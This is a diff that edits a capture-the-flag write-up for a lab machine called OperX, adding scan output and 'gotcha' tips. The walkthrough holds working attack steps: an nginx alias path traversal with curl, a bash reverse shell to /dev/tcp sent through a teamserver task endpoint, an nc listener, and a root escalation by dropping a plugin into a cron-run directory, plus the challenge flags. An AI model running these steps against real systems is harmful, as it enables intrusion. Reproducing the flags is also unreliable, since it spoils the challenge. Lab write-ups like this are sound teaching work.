@@ -7,12 +7,15 @@ OperX is a two stage machine: a NetWatch DoH box with an nginx alias traversal e
 The nginx config has a trailing slash location/alias mismatch. The relative form of the traversal works while the absolute form does not:
 
 ```bash
+$ nmap -Pn -p- --min-rate 2000 -T4 10.10.102.214
+PORT    STATE SERVICE
+443/tcp open  https
 $ curl -sk --path-as-is "https://10.10.102.214/metrics../"
 $ curl -sk --path-as-is "https://10.10.102.214/metrics../config/doh-server.conf"
 $ curl -sk --path-as-is "https://10.10.102.214/metrics../vpn/operator1.conf" -o operator1.conf
 ```
 
-The config discloses the DoH setup and, more importantly, a WireGuard operator profile.
+The config discloses the DoH setup and, more importantly, a WireGuard operator profile. The gotcha: /metrics../opt/doh-server/x 404s while /metrics../config/doh-server.conf works, because the traversal is relative to the alias parent.
 
 ## The WireGuard pivot
 
@@ -42,13 +45,14 @@ $ curl -s http://10.250.40.1:40056/session/1/task \
   -H "Content-Type: application/json" \
   -d '{"cmd":"bash -c \"bash -i >& /dev/tcp/10.250.40.2:4444 0>&1\""}'
 $ nc -lvnp 4444
+$ python3 -c 'import pty; pty.spawn("/bin/bash")'   # then stty raw -echo
 red-op@op-jumpbox:~$ cat user.txt
 nestcon{operx_user_7684af15c1c1}
 ```
 
 ## Root, the plugin cron
 
-/opt/teamserver/plugins/ is world writable, and root's crontab executes every *.py in it each minute via importlib. Dropping a plugin that reads the root flag is the whole privesc:
+/opt/teamserver/plugins/ is world writable, and root's crontab executes every *.py in it each minute via /opt/teamserver/scripts/run_plugins.py, an importlib exec_module loop. Dropping a plugin that reads the root flag is the whole privesc:
 
 ```bash
 $ cat > /opt/teamserver/plugins/r00t.py << 'PYEOF'
@@ -60,4 +64,4 @@ $ cat /tmp/rf
 nestcon{operx_root_26df5aaadd55}
 ```
 
-There is also an HTTP plugin install endpoint behind an operator key from the teamserver config, which holds database credentials on top of everything else.
+There is also an HTTP plugin install endpoint behind an operator key from the teamserver config, which holds database credentials on top of everything else. Gotchas: wg-quick rejects dashed config filenames, copy them to /etc/wireguard first, and the box can go dark platform side, so retry the spawn rather than assuming the box is down.
